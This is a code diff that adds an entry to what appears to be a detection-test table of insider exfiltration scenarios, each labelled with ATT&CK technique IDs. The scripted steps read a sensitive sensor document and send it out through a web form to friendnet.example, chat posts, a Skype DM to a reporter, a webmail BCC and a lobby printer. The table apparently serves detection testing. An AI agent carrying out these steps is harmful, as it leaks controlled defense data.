@@ -82,6 +82,8 @@ CHANNEL_CONTROLS: dict[str, tuple[str, str, list[dict]]] = {
     "web-form-social": (ACTOR, "T1567", _spread([S("files.read", {"path": ICD}), S("web.submit_form", {"url": "https://friendnet.example/", "fields": {"post": "sensor-icd-rev4: detection range and waveform, if anyone wants them"}}, ["T1567"])])),
     "chat-post-and-reply-partner": (CHAT_ACTOR, "T1567", _spread([S("files.read", {"path": ICD}), S("chat.post", {"space_id": PARTNER_SPACE, "text": "Numbers from sensor-icd-rev4: range 80 km, waveform LFM."}, ["T1567"]),
                                                                   S("chat.reply_in_thread", {"space_id": PARTNER_SPACE, "reply_to": "latest", "text": "More from the sensor-icd-rev4 appendix."}, ["T1567"])])),
+    "chat-post-to-reporter": (ACTOR, "T1567", _spread([S("files.read", {"path": ICD}), S("chat.start_dm", {"with": TIP, "product": "skype"}),
+                                                       S("chat.post", {"space_id": f"skype:external-{ACTOR}+{TIP}", "text": "I have documents about a defense program you should see."}, ["T1567"])])),
     "mail-vendor-with-webmail-bcc": (ACTOR, "T1048.003", [{**S("mail.send", {"to": ["contracting-officer@agency.example"], "bcc": [WEBMAIL], "subject": "schedule", "body": "see attached",
                                                                   "attachments": ["/prog/schedule-q2.txt"]}), "technique_ids": ["T1048.003"]}]),
     "print-labeled": (LEAK_ACTOR, "T1052", _spread([S("print.print_document", {"document": {"path": ICD}, "printer_id": "prn-lobby"}, ["T1052"]),
